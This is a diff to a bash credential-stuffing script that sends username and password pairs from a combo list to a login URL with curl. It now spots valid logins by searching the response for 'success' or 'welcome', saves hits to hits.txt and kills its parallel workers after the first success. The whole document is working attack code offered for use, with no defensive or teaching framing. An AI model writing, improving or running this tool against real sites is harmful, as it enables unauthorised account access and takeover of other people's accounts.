@@ -1,8 +1,12 @@
-USERNAME=""
-MODE="combo"  # combo or single
+FOUND=0
 
 worker() {
   line="$1"
+
+  # Stop if already found
+  if [ "$FOUND" -eq 1 ]; then
+    return
+  fi
 
   if [ "$MODE" == "single" ]; then
     user="$USERNAME"
@@ -12,19 +16,20 @@ worker() {
     pass="${line##*:}"
   fi
 
-  if [[ -z "$user" || -z "$pass" ]]; then
-    echo -e "\033[1;33m[!] Skipping bad format: $line\033[0m"
-    return
-  fi
-
-  code=$(curl -s -o /dev/null -w "%{http_code}" \
+  response=$(curl -s \
     -X POST "$URL" \
     -d "username=$user&password=$pass" \
     --max-time 5)
 
-  if [ "$code" == "200" ]; then
-    echo -e "\033[0;32m[+] VALID -> $user:$pass\033[0m"
+  # ===== DETECT SUCCESS =====
+  if echo "$response" | grep -qi "success\|welcome"; then
+    echo -e "\033[0;32m[+] FOUND VALID -> $user:$pass\033[0m"
     echo "$user:$pass" >> hits.txt
+
+    FOUND=1
+
+    # Kill all background jobs
+    pkill -P $$ 2>/dev/null
   else
     echo -e "\033[0;31m[-] INVALID -> $user:$pass\033[0m"
   fi
